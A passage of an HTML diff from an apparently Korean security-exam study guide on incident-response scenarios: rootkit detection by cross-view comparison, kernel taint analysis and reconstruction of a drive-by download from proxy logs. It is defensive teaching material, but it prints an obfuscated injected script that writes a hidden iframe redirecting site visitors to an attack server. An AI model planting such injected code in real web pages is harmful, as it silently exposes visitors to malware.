+<li>바인드 셸 대응(인바운드 차단)을 리버스 셸 대응으로 쓴다. 리버스 셸의 핵심 대책은 Egress 필터링이다.</li>
+<li>웹 로그에 공격 줄이 없다고 침투 경로를 웹이 아니라고 단정한다. POST 본문의 인자는 접근 로그에 남지 않는다. 웹 방화벽 로그나 감사 로그로 확인한다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 4 -->
+<h2 id="s4">4. 시나리오 ② 루트킷</h2>
+
+<p>루트킷(Rootkit)은 관리자 권한을 얻은 침입자가 그 권한을 유지하려고 프로세스·파일·네트워크 연결·커널 모듈 같은 흔적을 운영체제의 조회 결과에서 숨기는 도구 모음이다. 숨기는 층(명령어 교체, 공유 라이브러리 선적재, 커널 모듈)과 <code>rpm -Va</code>·<code>/etc/ld.so.preload</code>·<code>lsmod</code> 점검은 <a href="k03-system-hacking.html#s8">K03 8절</a>에서, chkrootkit·rkhunter 같은 점검 도구는 <a href="k17-check-tools.html">K17</a>에서 다뤘다. 시나리오 문제에서 묻는 것은 그 다음이다. <strong>무엇을 보고 루트킷을 의심했는가</strong>, <strong>어느 층에 숨었다고 판단하는가</strong>, <strong>왜 지우지 않고 재설치하는가</strong>.</p>
+
+<h3>상황</h3>
+
+<p>경계 방화벽 담당자가 web02(10.0.0.16)에서 198.51.100.50의 443번으로 5분마다 나가는 연결을 발견했다. 그런데 web02 관리자는 "<code>ss</code>로 보면 그런 연결이 없다"고 답했다.</p>
+
+<pre><code># 경계 방화벽 fw01의 로그 (전달 체인에 넣은 LOG 규칙)
+Dec  8 09:00:02 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.100.50 LEN=60 ... PROTO=TCP SPT=51834 DPT=443 ... SYN URGP=0
+Dec  8 09:05:02 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.100.50 LEN=60 ... PROTO=TCP SPT=51902 DPT=443 ... SYN URGP=0
+Dec  8 09:10:03 fw01 kernel: FWD-OUT IN=eth1 OUT=eth0 SRC=10.0.0.16 DST=198.51.100.50 LEN=60 ... PROTO=TCP SPT=52011 DPT=443 ... SYN URGP=0</code></pre>
+
+<ul>
+<li>방화벽은 web02 밖에 있는 장비다. web02 안에서 무엇을 조작해도 이 기록은 바뀌지 않는다. "외부 관점"이다.</li>
+<li>5분(약 300초) 간격으로 출발지 포트만 바뀌며 같은 목적지에 새 연결을 연다. 사람이 아니라 프로그램이 정해진 주기로 접속하는 비콘(Beacon) 모양이다(7절에서 간격을 계산한다).</li>
+</ul>
+
+<h3>세 관점으로 같은 것을 본다</h3>
+
+<p>교차 관점 비교(Cross-View Comparison)는 같은 대상을 서로 다른 경로(시스템 명령, 신뢰할 수 있는 별도 도구, 시스템 밖의 관찰)로 조회해 결과가 어긋나는 곳에서 은닉을 찾아내는 기법이다. 담당자는 읽기 전용 매체에 담아 온 정적 컴파일 도구(<code>/mnt/ir/bin/busybox</code>)를 함께 썼다.</p>
+
+<pre><code> 1  # ss -tanp | grep -c 198.51.100.50
+ 2  0
+ 3  # /mnt/ir/bin/busybox netstat -tnp | grep 198.51.100.50
+ 4  tcp        0      0 10.0.0.16:52011         198.51.100.50:443       ESTABLISHED 2290/kdevtmpd
+ 5  # ps -p 2290 -o pid,user,comm
+ 6      PID USER     COMMAND
+ 7  # /mnt/ir/bin/busybox ps | grep -w 2290
+ 8   2290 root       0:03 [kdevtmpd]
+ 9  # /mnt/ir/bin/busybox ls -l /proc/2290/exe
+10  lrwxrwxrwx    1 root     root             0 Dec  8 09:12 /proc/2290/exe -&gt; /usr/lib/x86_64-linux-gnu/.cache/kdevtmpd
+11  # cat /etc/ld.so.preload
+12  cat: /etc/ld.so.preload: No such file or directory
+13  # /mnt/ir/bin/busybox cat /etc/ld.so.preload
+14  /usr/lib/x86_64-linux-gnu/libnetsvc.so.1
+15  # /mnt/ir/bin/busybox cat /proc/sys/kernel/tainted
+16  0</code></pre>
+
+<ul>
+<li><strong>1~4행</strong>: 시스템의 <code>ss</code>는 0건, 정적 바이너리 busybox의 <code>netstat</code>은 그 연결과 PID 2290을 보여 준다. 같은 커널에 물었는데 답이 다르다. 차이는 "동적 링크 라이브러리를 거치느냐"뿐이다.</li>
+<li><strong>5~8행</strong>: 시스템 <code>ps</code>는 머리글만 출력한다(그런 프로세스 없음). busybox는 root 소유의 <code>[kdevtmpd]</code>를 보여 준다. 대괄호 이름은 원래 커널 스레드의 표시인데, 사용자 프로그램도 자기 이름을 이렇게 바꿀 수 있다.</li>
+<li><strong>9~10행</strong>: 진짜 커널 스레드는 실행 파일이 없어 <code>/proc/PID/exe</code> 링크가 비어 있다. 이 프로세스는 라이브러리 디렉터리 안의 숨김 디렉터리(.cache)에 있는 파일을 실행 중이다. 커널 스레드로 위장한 사용자 프로세스다.</li>
+<li><strong>11~14행</strong>: 시스템 <code>cat</code>에는 파일이 "없다". busybox에는 있다. <code>/etc/ld.so.preload</code>에 적힌 라이브러리는 동적 링크되는 <strong>모든</strong> 프로그램에 먼저 올라가므로, 그 라이브러리가 파일 목록·연결 목록 조회 함수를 가로채 자기 흔적과 이 설정 파일까지 걸러 낸다.</li>
+<li><strong>15~16행</strong>: 커널 오염(taint) 표시가 0이다. 서명 없는 외부 모듈이 올라온 흔적은 없다. 지금까지의 근거로는 <strong>사용자 모드(User Mode)의 라이브러리 선적재형</strong> 루트킷으로 판단한다. 다만 커널 쪽 은닉이 없다는 "증명"은 아니다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 290" role="img" xmlns="http://www.w3.org/2000/svg"><title>세 관점의 교차 비교 결과</title><defs></defs>
+<rect x="190" y="10" width="160" height="44" rx="6" class="bx-proc"/><text x="270" y="30" class="t-c t-b">외부 관찰</text><text x="270" y="47" class="t-c t-s">경계 방화벽 로그</text>
+<rect x="370" y="10" width="160" height="44" rx="6" class="bx-proc"/><text x="450" y="30" class="t-c t-b">정적 도구</text><text x="450" y="47" class="t-c t-s">busybox(외부 매체)</text>
+<rect x="550" y="10" width="160" height="44" rx="6" class="bx-cipher"/><text x="630" y="30" class="t-c t-b">시스템 도구</text><text x="630" y="47" class="t-c t-s">ss · ps · cat</text>
+<rect x="10" y="66" width="170" height="40" rx="6" class="bx"/><text x="95" y="91" class="t-c t-sk">198.51.100.50:443 연결</text>
+<rect x="10" y="114" width="170" height="40" rx="6" class="bx"/><text x="95" y="139" class="t-c t-sk">PID 2290 프로세스</text>
+<rect x="10" y="162" width="170" height="40" rx="6" class="bx"/><text x="95" y="187" class="t-c t-sk">/etc/ld.so.preload</text>
+<text x="270" y="92" class="t-c t-b">보임</text><text x="450" y="92" class="t-c t-b">보임</text><text x="630" y="92" class="t-c t-bad">안 보임</text>
+<text x="270" y="140" class="t-c t-s">(볼 수 없음)</text><text x="450" y="140" class="t-c t-b">보임</text><text x="630" y="140" class="t-c t-bad">안 보임</text>
+<text x="270" y="188" class="t-c t-s">(볼 수 없음)</text><text x="450" y="188" class="t-c t-b">보임</text><text x="630" y="188" class="t-c t-bad">안 보임</text>
+<path d="M10 110 L710 110" class="ln-thin"/><path d="M10 158 L710 158" class="ln-thin"/>
+<rect x="10" y="218" width="700" height="62" rx="6" class="bx-key"/>
+<text x="360" y="242" class="t-c t-b">정적 도구와 시스템 도구 사이에서 갈린다 → 동적 라이브러리 층에서 숨김</text>
+<text x="360" y="266" class="t-c t-sk">정적 도구도 못 보고 외부에서만 보였다면 → 커널 층(LKM)을 의심</text>
+</svg>
+<figcaption><b>그림 K18-9</b> 교차 관점 비교. 어느 두 관점 사이에서 결과가 갈리는지가 은닉된 층을 가리킨다. 외부 관찰은 연결만 볼 수 있고 프로세스·파일은 볼 수 없다.</figcaption>
+</figure>
+
+<div class="deep"><strong>심화 — 정적 바이너리는 왜 속지 않나</strong>
+<p>동적으로 링크된 프로그램은 실행될 때 동적 링커(<code>ld.so</code>)가 필요한 공유 라이브러리를 메모리에 올린다. 이때 <code>LD_PRELOAD</code> 환경 변수나 <code>/etc/ld.so.preload</code>에 적힌 라이브러리가 가장 먼저 올라가고, 같은 이름의 함수가 있으면 그것이 이긴다. 루트킷 라이브러리가 디렉터리 읽기 함수(<code>readdir</code>)를 바꿔 두면 <code>/proc</code> 아래 PID 디렉터리를 하나씩 읽는 <code>ps</code>가 특정 PID를 건너뛰게 된다. 정적으로 링크된 프로그램은 동적 링커를 거치지 않으므로 이 가로채기를 받지 않는다. 그러나 커널 모듈이 시스템 호출이나 <code>/proc</code> 자체가 돌려주는 내용을 바꾸면 정적 프로그램도 같은 거짓말을 듣는다. 그때는 시스템 밖의 관점(방화벽·네트워크 탭, 다른 매체로 부팅한 뒤의 디스크 검사, 메모리 덤프 분석)만 믿을 수 있다. 또 사용자 모드 루트킷은 가로챈 함수만 속이므로, 연결 목록을 다른 경로(예: netlink 소켓)로 얻는 도구에는 구멍이 생기기도 한다. 도구마다 결과가 들쭉날쭉한 것 자체가 단서다.</p>
+</div>
+
+<h3>커널 모듈형이 의심될 때: 오염 표시 읽기</h3>
+
+<p>다른 서버 db02에서는 정적 도구로도 연결이 보이지 않았다. 이때 볼 수 있는 단서 하나가 커널 오염(taint) 표시다. 리눅스 커널은 서명되지 않았거나 커널 소스 트리 밖에서 빌드된 모듈이 올라오면 그 사실을 비트로 기록하고, 이 값은 모듈을 내려도 재부팅 전까지 지워지지 않는다.</p>
+
+<pre><code># /mnt/ir/bin/busybox cat /proc/sys/kernel/tainted
+12288
+# /mnt/ir/bin/busybox dmesg | grep -i taint
+[ 5012.331907] ipt_monitor: loading out-of-tree module taints kernel.
+[ 5012.332415] ipt_monitor: module verification failed: signature and/or required key missing - tainting kernel
+# /mnt/ir/bin/busybox grep -c ipt_monitor /proc/modules
+0
+# uptime -s
+2026-12-06 22:41:17</code></pre>
+
+<figure class="fig">
+<svg viewBox="0 0 720 200" role="img" xmlns="http://www.w3.org/2000/svg"><title>커널 오염 값 12288을 비트로 풀기</title><defs></defs>
+<text x="10" y="22" class="t-b">tainted = 12288 = 8192 + 4096</text>
+<text x="12" y="52" class="t-s">비트</text>
+<text x="66" y="52" class="t-c t-s">15</text><text x="106" y="52" class="t-c t-s">14</text><text x="146" y="52" class="t-c t-s">13</text><text x="186" y="52" class="t-c t-s">12</text><text x="226" y="52" class="t-c t-s">11</text><text x="266" y="52" class="t-c t-s">10</text><text x="306" y="52" class="t-c t-s">9</text><text x="346" y="52" class="t-c t-s">8</text><text x="386" y="52" class="t-c t-s">7</text><text x="426" y="52" class="t-c t-s">6</text><text x="466" y="52" class="t-c t-s">5</text><text x="506" y="52" class="t-c t-s">4</text><text x="546" y="52" class="t-c t-s">3</text><text x="586" y="52" class="t-c t-s">2</text><text x="626" y="52" class="t-c t-s">1</text><text x="666" y="52" class="t-c t-s">0</text>
+<rect x="48" y="60" width="36" height="34" class="bx"/><rect x="88" y="60" width="36" height="34" class="bx"/><rect x="128" y="60" width="36" height="34" class="bx-cipher"/><rect x="168" y="60" width="36" height="34" class="bx-cipher"/><rect x="208" y="60" width="36" height="34" class="bx"/><rect x="248" y="60" width="36" height="34" class="bx"/><rect x="288" y="60" width="36" height="34" class="bx"/><rect x="328" y="60" width="36" height="34" class="bx"/><rect x="368" y="60" width="36" height="34" class="bx"/><rect x="408" y="60" width="36" height="34" class="bx"/><rect x="448" y="60" width="36" height="34" class="bx"/><rect x="488" y="60" width="36" height="34" class="bx"/><rect x="528" y="60" width="36" height="34" class="bx"/><rect x="568" y="60" width="36" height="34" class="bx"/><rect x="608" y="60" width="36" height="34" class="bx"/><rect x="648" y="60" width="36" height="34" class="bx"/>
+<text x="66" y="82" class="t-c t-m">0</text><text x="106" y="82" class="t-c t-m">0</text><text x="146" y="82" class="t-c t-m t-b">1</text><text x="186" y="82" class="t-c t-m t-b">1</text><text x="226" y="82" class="t-c t-m">0</text><text x="266" y="82" class="t-c t-m">0</text><text x="306" y="82" class="t-c t-m">0</text><text x="346" y="82" class="t-c t-m">0</text><text x="386" y="82" class="t-c t-m">0</text><text x="426" y="82" class="t-c t-m">0</text><text x="466" y="82" class="t-c t-m">0</text><text x="506" y="82" class="t-c t-m">0</text><text x="546" y="82" class="t-c t-m">0</text><text x="586" y="82" class="t-c t-m">0</text><text x="626" y="82" class="t-c t-m">0</text><text x="666" y="82" class="t-c t-m">0</text>
+<path d="M146 94 L146 150" class="ln-dash"/><path d="M186 94 L186 120" class="ln-dash"/><path d="M666 94 L666 120" class="ln-dash"/>
+<rect x="176" y="120" width="270" height="26" rx="4" class="bx-cipher"/><text x="311" y="138" class="t-c t-sk">비트 12 (4096) O: 소스 트리 밖 모듈</text>
+<rect x="20" y="150" width="250" height="26" rx="4" class="bx-cipher"/><text x="145" y="168" class="t-c t-sk">비트 13 (8192) E: 서명 없는 모듈</text>
+<rect x="520" y="120" width="190" height="26" rx="4" class="bx-note"/><text x="615" y="138" class="t-c t-sk">비트 0 (1) P: 독점 모듈</text>
+<text x="360" y="194" class="t-c t-s">값이 0이 아니면 dmesg에서 언제, 어떤 모듈 때문에 켜졌는지 찾는다</text>
+</svg>
+<figcaption><b>그림 K18-10</b> 커널 오염 값의 해석 예. 12288은 비트 12와 13이 켜진 값이다. 각 비트는 한 번 켜지면 재부팅 전까지 남는다(비트 배치는 리눅스 커널 문서의 오염 플래그 표 기준, 일부만 표시).</figcaption>
+</figure>
+
+<ul>
+<li><strong>tainted 12288</strong>: 커널 소스 밖에서 빌드된 모듈(O)과 서명 검증을 통과하지 못한 모듈(E)이 올라온 적이 있다.</li>
+<li><strong>dmesg</strong>: 그 모듈의 이름(ipt_monitor, 이 예의 가상 이름)과 시각이 남았다. 대괄호 안 숫자는 부팅 후 경과 초다. <code>uptime -s</code>의 부팅 시각(12-06 22:41:17)에 5012초(약 1시간 23분 32초)를 더하면 12월 7일 00:04:49 무렵 적재됐다. 이 시각 전후의 인증 로그·감사 로그가 침입 경로를 가리킨다.</li>
+<li><strong>/proc/modules에 0건</strong>: 적재 기록은 있는데 현재 목록에는 없다. 내려갔거나 <strong>목록에서 자신을 숨겼다</strong>. LKM(Loadable Kernel Module), 곧 적재형 커널 모듈로 된 루트킷의 대표적 정황이다.</li>
+<li>판단 주의: VirtualBox 게스트 도구나 일부 제조사 드라이버처럼 정상 모듈도 O·E를 켠다. 자산 대장과 기준선(Baseline)의 모듈 목록과 비교해 "설명되지 않는 모듈"인지 본다.</li>
+</ul>
+
+<h3>판단에서 대응으로</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 310" role="img" xmlns="http://www.w3.org/2000/svg"><title>루트킷이 의심될 때 대응 흐름</title><defs><marker id="k18m13" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="250" y="10" width="220" height="40" rx="6" class="bx-cipher"/><text x="360" y="35" class="t-c t-b">관점 사이의 불일치 발견</text>
+<rect x="250" y="76" width="220" height="44" rx="6" class="bx-proc"/><text x="360" y="96" class="t-c t-b">증거 보존</text><text x="360" y="113" class="t-c t-s">메모리 덤프 → 디스크 이미지·해시</text>
+<rect x="250" y="146" width="220" height="44" rx="6" class="bx-proc"/><text x="360" y="166" class="t-c t-b">침입 경로·범위 분석</text><text x="360" y="183" class="t-c t-s">외부 로그·사본으로, 같은 지표 검색</text>
+<rect x="250" y="216" width="220" height="44" rx="6" class="bx-key"/><text x="360" y="236" class="t-c t-b">깨끗한 매체로 재설치</text><text x="360" y="253" class="t-c t-s">백업은 침입 이전 것만</text>
+<rect x="250" y="276" width="220" height="28" rx="6" class="bx-proc"/><text x="360" y="295" class="t-c t-sk">원인 패치 · 비밀값 전부 교체</text>
+<path d="M360 50 L360 76" class="ln" marker-end="url(#k18m13)"/><path d="M360 120 L360 146" class="ln" marker-end="url(#k18m13)"/><path d="M360 190 L360 216" class="ln" marker-end="url(#k18m13)"/><path d="M360 260 L360 276" class="ln" marker-end="url(#k18m13)"/>
+<rect x="10" y="76" width="210" height="44" rx="6" class="bx-cipher"/><text x="115" y="96" class="t-c t-sk">전원부터 끄기</text><text x="115" y="113" class="t-c t-sb">숨은 프로세스·모듈 소실</text>
+<rect x="10" y="216" width="210" height="44" rx="6" class="bx-cipher"/><text x="115" y="236" class="t-c t-sk">.so만 지우고 재부팅</text><text x="115" y="253" class="t-c t-sb">다른 백도어가 남는다</text>
+<path d="M220 98 L250 98" class="ln-bad-dash"/><path d="M220 238 L250 238" class="ln-bad-dash"/>
+<rect x="500" y="76" width="210" height="44" rx="6" class="bx-note"/><text x="605" y="96" class="t-c t-sk">감염 시스템의 명령은</text><text x="605" y="113" class="t-c t-sk">믿지 않는다</text>
+<rect x="500" y="146" width="210" height="44" rx="6" class="bx-note"/><text x="605" y="166" class="t-c t-sk">루트킷은 침입 경로를</text><text x="605" y="183" class="t-c t-sk">알려 주지 않는다</text>
+<rect x="500" y="216" width="210" height="44" rx="6" class="bx-note"/><text x="605" y="236" class="t-c t-sk">root를 빼앗긴 시스템은</text><text x="605" y="253" class="t-c t-sk">"깨끗함"을 증명 못 한다</text>
+</svg>
+<figcaption><b>그림 K18-11</b> 루트킷 의심 시의 대응 흐름. 왼쪽 붉은 상자는 흔한 잘못, 오른쪽은 각 단계의 이유다. 전원을 끄기 전 메모리를 먼저 뜨는 것은 숨은 모듈·프로세스가 메모리에만 온전히 남기 때문이다.</figcaption>
+</figure>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th>질문</th><th>모범 판단</th></tr></thead>
+<tbody>
+<tr><td>루트킷을 의심한 근거</td><td>외부 방화벽에 보이는 연결이 서버의 <code>ss</code>에는 없고, 정적 도구에는 보인다. 시스템 <code>cat</code>으로는 <code>/etc/ld.so.preload</code>가 없는데 정적 도구로는 있다</td></tr>
+<tr><td>은닉 층</td><td>동적 라이브러리 선적재(사용자 모드). 커널 오염 표시 0, 정적 도구가 정상 동작</td></tr>
+<tr><td>공격자 권한</td><td>root. <code>/etc/ld.so.preload</code>와 시스템 라이브러리 디렉터리는 root만 쓸 수 있고, 숨은 프로세스가 root로 돈다</td></tr>
+<tr><td>대응</td><td>메모리·디스크 증거 확보 → 외부 로그로 침입 경로 분석 → 깨끗한 매체로 재설치 → 원인 패치 → 서버에 있던 모든 비밀값(계정 암호, SSH 키, 인증서 개인키[Private Key], DB 접속 정보) 교체 → 같은 지표(198.51.100.50, 파일 해시·경로)로 다른 서버 검색</td></tr>
+</tbody>
+</table>
+</div>
+
+<div class="tip"><strong>답안 쓰는 법 — 루트킷</strong>
+<ul>
+<li>탐지 근거는 "어긋남"으로 쓴다: "A로 보면 있고 B로 보면 없다. 따라서 B가 거치는 층이 조작됐다."</li>
+<li>"재설치해야 하는 이유" 단골 문장: "관리자 권한을 가진 공격자는 시스템의 모든 조회 결과와 점검 도구까지 조작할 수 있으므로, 제거 후에도 시스템이 깨끗하다는 것을 확인할 수 없다."</li>
+<li>점검 도구 이름(chkrootkit, rkhunter)과 원리(알려진 시그니처[Signature], 파일 변조, 교차 비교)를 짝지어 쓴다. 상세는 K17.</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>"루트킷 = root 권한을 얻는 도구"로 정의한다. 루트킷의 본질은 <strong>얻은 권한을 숨겨서 유지</strong>하는 것이다. 권한 획득은 다른 취약점으로 먼저 한다.</li>
+<li>감염 서버의 <code>ps</code>, <code>ls</code>, <code>netstat</code>으로 "아무것도 없음"을 확인하고 정상 판정한다.</li>
+<li>chkrootkit이 "not infected"라고 했으니 안전하다고 쓴다. 알려진 시그니처만 찾으므로 새 루트킷과 커널 층의 루트킷은 놓칠 수 있다(미탐[False Negative]).</li>
+</ul>
+</div>
+
+<!-- ====================================================== 5 -->
+<h2 id="s5">5. 시나리오 ③ 드라이브 바이 다운로드</h2>
+
+<p>드라이브 바이 다운로드(Drive-by Download)는 사용자가 웹 페이지를 방문하는 것만으로, 내려받기나 실행을 승인하지 않았는데도 브라우저나 플러그인의 취약점을 통해 악성코드가 내려받아져 실행되는 공격이다. 변조된 정상 사이트(경유지)가 방문자를 공격 서버(유포지)로 넘기고, 유포지의 익스플로잇 킷(Exploit Kit)이 방문자의 환경에 맞는 공격 코드를 고르는 구조는 <a href="../../pilgi/vol2-concepts/s13-client-security-concept.html#s12">필기 SECTION 13의 12절</a>에 있다. 실기에서는 사용자 PC 쪽 기록, 특히 <strong>프록시 로그</strong>에서 그 연쇄를 찾아내는 것이 핵심이다.</p>
+
+<h3>상황</h3>
+
+<p>12월 8일 10:12 사내 PC-23(10.10.5.23)의 백신이 <code>AppData\Local\Temp\update.exe</code>를 탐지했다. 사용자는 "업무 중 뉴스 사이트만 봤고 아무것도 내려받지 않았다"고 했다. 사내 인터넷은 Squid 프록시를 거친다.</p>
+
+<pre><code># grep '10.10.5.23 ' /var/log/squid/access.log | awk '$1 &gt;= 1796692320 &amp;&amp; $1 &lt; 1796692500'
+1 1796692320.114    182 10.10.5.23 TCP_MISS/200 48211 GET http://news.example.com/ - HIER_DIRECT/203.0.113.10 text/html
+2 1796692320.530     74 10.10.5.23 TCP_MISS/302 412 GET http://cnt.example.net/c.php?id=77 - HIER_DIRECT/203.0.113.80 text/html
+3 1796692320.733    211 10.10.5.23 TCP_MISS/200 9120 GET http://198.51.100.77/q/land.php - HIER_DIRECT/198.51.100.77 text/html
+4 1796692321.950    388 10.10.5.23 TCP_MISS/200 30417 GET http://198.51.100.77/q/f.bin - HIER_DIRECT/198.51.100.77 application/octet-stream
+5 1796692323.207    641 10.10.5.23 TCP_MISS/200 245760 GET http://198.51.100.77/d/update.jpg - HIER_DIRECT/198.51.100.77 application/x-msdownload
+6 1796692384.002    120 10.10.5.23 TCP_MISS/200 64 POST http://cdn-upd.example.net/gate.php - HIER_DIRECT/198.51.100.23 text/html
+7 1796692445.517    118 10.10.5.23 TCP_MISS/200 64 POST http://cdn-upd.example.net/gate.php - HIER_DIRECT/198.51.100.23 text/html</code></pre>
+
+<p>맨 앞 숫자는 설명용 줄 번호다. Squid 기본(native) 형식의 열은 다음과 같다.</p>
+
+<div class="tbl-wrap">
+<table>
+<thead><tr><th class="c">열</th><th>예</th><th>뜻</th></tr></thead>
+<tbody>
+<tr><td class="c">1</td><td><code>1796692320.114</code></td><td>기록 시각. 유닉스 시각(초.밀리초). 1796692320은 2026-12-08 10:12:00 KST. 몇 초 안의 순서를 따질 때는 2열의 처리 시간도 함께 본다</td></tr>
+<tr><td class="c">2</td><td><code>182</code></td><td>처리에 걸린 시간(밀리초)</td></tr>
+<tr><td class="c">3</td><td><code>10.10.5.23</code></td><td>클라이언트 IP</td></tr>
+<tr><td class="c">4</td><td><code>TCP_MISS/200</code></td><td>캐시 결과/HTTP 상태 코드(Status Code). MISS는 캐시에 없어 원 서버에서 가져왔다는 뜻</td></tr>
+<tr><td class="c">5</td><td><code>48211</code></td><td>클라이언트에 보낸 바이트 수</td></tr>
+<tr><td class="c">6~7</td><td><code>GET http://…</code></td><td>메서드와 URL</td></tr>
+<tr><td class="c">8</td><td><code>-</code></td><td>인증된 사용자 이름(없으면 -)</td></tr>
+<tr><td class="c">9</td><td><code>HIER_DIRECT/203.0.113.10</code></td><td>어떻게 가져왔나/실제 접속한 서버 IP</td></tr>
+<tr><td class="c">10</td><td><code>text/html</code></td><td>응답의 Content-Type</td></tr>
+</tbody>
+</table>
+</div>
+
+<ul>
+<li><strong>1행</strong>: 사용자가 연 뉴스 사이트 첫 페이지. 여기까지는 정상이다.</li>
+<li><strong>2행</strong>: 0.4초 뒤 사용자가 들어간 적 없는 다른 도메인의 카운터 주소로 요청이 가고 302(다른 곳으로 이동) 응답을 받았다. 1행 페이지에 숨겨진 코드가 브라우저를 넘긴 것이다. 중간 리다이렉트를 두면 유포지 주소가 경유지 소스에 드러나지 않는다.</li>
+<li><strong>3행</strong>: 302가 가리킨 곳, 도메인 없이 IP로 된 서버의 랜딩 페이지(Landing Page). 익스플로잇 킷이 브라우저·플러그인 버전을 확인하는 단계다.</li>
+<li><strong>4행</strong>: 1.2초 뒤 이진 데이터(<code>application/octet-stream</code>)를 받는다. 확인된 환경에 맞춘 취약점 공격 코드로 추정한다.</li>
+<li><strong>5행</strong>: 이름은 <code>.jpg</code>인데 Content-Type이 윈도우 실행 파일(<code>application/x-msdownload</code>), 크기 240KB다. 확장자 위장이다. 1행부터 3.1초 만에 5단계가 끝났다. 사람이 클릭할 시간이 아니다.</li>
+<li><strong>6~7행</strong>: 약 1분 간격으로 또 다른 도메인(실제 접속 IP 198.51.100.23)의 <code>gate.php</code>에 POST하고 64바이트를 받는다. 감염된 악성코드가 C&amp;C 서버에 보고하고 지시를 받는 비콘이다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 330" role="img" xmlns="http://www.w3.org/2000/svg"><title>프록시 로그로 재구성한 드라이브 바이 다운로드 연쇄</title><defs><marker id="k18m14" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k18m15" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="10" y="130" width="120" height="60" rx="8" class="bx-plain"/><text x="70" y="156" class="t-c t-b">PC-23</text><text x="70" y="176" class="t-c t-s">10.10.5.23</text>
+<rect x="210" y="10" width="200" height="50" rx="6" class="bx-plain"/><text x="310" y="32" class="t-c t-b">경유지</text><text x="310" y="50" class="t-c t-s">news.example.com (변조됨)</text>
+<rect x="210" y="80" width="200" height="50" rx="6" class="bx-note"/><text x="310" y="102" class="t-c t-b">중간 리다이렉트</text><text x="310" y="120" class="t-c t-s">cnt.example.net → 302</text>
+<rect x="210" y="150" width="200" height="90" rx="6" class="bx-cipher"/><text x="310" y="172" class="t-c t-b">유포지 198.51.100.77</text><text x="310" y="194" class="t-c t-s">③ land.php: 환경 확인</text><text x="310" y="212" class="t-c t-s">④ f.bin: 공격 코드</text><text x="310" y="230" class="t-c t-s">⑤ update.jpg = 실행 파일</text>
+<rect x="210" y="262" width="200" height="50" rx="6" class="bx-cipher"/><text x="310" y="284" class="t-c t-b">C&amp;C 198.51.100.23</text><text x="310" y="302" class="t-c t-s">⑥⑦ gate.php 약 60초마다</text>
+<path d="M130 145 L208 40" class="ln" marker-end="url(#k18m14)"/><text x="150" y="80" class="t-s">①</text>
+<path d="M130 155 L208 108" class="ln-bad" marker-end="url(#k18m15)"/><text x="160" y="122" class="t-sb">②</text>
+<path d="M130 165 L208 190" class="ln-bad" marker-end="url(#k18m15)"/>
+<path d="M130 180 L208 284" class="ln-bad-dash" marker-end="url(#k18m15)"/>
+<rect x="450" y="10" width="260" height="300" rx="8" class="bx"/>
+<text x="580" y="34" class="t-c t-b">시각(10:12:00 기준)</text>
+<text x="470" y="64" class="t-m">+0.000</text><text x="560" y="64" class="t-sk">① 뉴스 페이지</text>
+<text x="470" y="94" class="t-m">+0.416</text><text x="560" y="94" class="t-sk">② 숨은 요청 302</text>
+<text x="470" y="124" class="t-m">+0.619</text><text x="560" y="124" class="t-sk">③ 랜딩 페이지</text>
+<text x="470" y="154" class="t-m">+1.836</text><text x="560" y="154" class="t-sk">④ 공격 코드</text>
+<text x="470" y="184" class="t-m">+3.093</text><text x="560" y="184" class="t-sk">⑤ 실행 파일</text>
+<text x="470" y="226" class="t-m">+63.89</text><text x="560" y="226" class="t-sk">⑥ 첫 비콘</text>
+<text x="470" y="256" class="t-m">+125.4</text><text x="560" y="256" class="t-sk">⑦ 둘째 비콘</text>
+<text x="580" y="292" class="t-c t-sb">①→⑤ 3.1초, 사용자 조작 없음</text>
+</svg>
+<figcaption><b>그림 K18-12</b> 프록시 로그 일곱 줄을 연쇄로 다시 그린 것. 오른쪽은 첫 요청 기준 경과 초(1행 시각을 뺀 값)다. 경유지는 피해자이기도 하다. 차단할 곳은 유포지와 C&amp;C다.</figcaption>
+</figure>
+
+<h3>경유지에 심긴 코드</h3>
+
+<p>분석 환경에서 경유지 첫 페이지를 받아 숨은 코드를 찾았다. 이런 코드는 보통 문자열을 인코딩해 눈에 띄지 않게 한다.</p>
+
+<pre><code>$ curl -s http://news.example.com/ | grep -n 'unescape'
+1873:&lt;script&gt;document.write(unescape("%3Ciframe%20src%3D%22http%3A%2F%2Fcnt.example.net%2Fc.php%3Fid%3D77%22%20width%3D%220%22%20height%3D%220%22%3E%3C%2Fiframe%3E"));&lt;/script&gt;
+$ python3 -c 'import sys, urllib.parse; print(urllib.parse.unquote(sys.argv[1]))' '%3Ciframe%20src%3D%22http%3A%2F%2Fcnt.example.net%2Fc.php%3Fid%3D77%22%20width%3D%220%22%20height%3D%220%22%3E%3C%2Fiframe%3E'
+&lt;iframe src="http://cnt.example.net/c.php?id=77" width="0" height="0"&gt;&lt;/iframe&gt;</code></pre>
+
+<ul>
+<li>1~2행: 페이지 1873행, 본문 끝 근처에 <code>unescape</code>로 풀어서 <code>document.write</code>로 써 넣는 스크립트가 있다. 소스에서 "iframe"이라는 글자를 검색해도 걸리지 않게 한 것이다.</li>
+<li>3~4행: 풀면 가로·세로 0인 iframe이 나온다. 화면에 보이지 않는 프레임(Frame)이 프록시 로그 2행의 요청을 만들었다. 경유지와 유포지가 이렇게 연결된다.</li>
+<li>분석 환경 주의: 유포지는 같은 IP의 반복 방문이나 분석 환경을 알아보고 공격 코드를 주지 않기도 한다. 재현이 안 된다고 "오탐"으로 닫지 않는다(6절).</li>
+</ul>
+
+<h3>PC 쪽 기록</h3>
+
+<pre><code>UtcTime (Sysmon)         ID  Image                                         내용
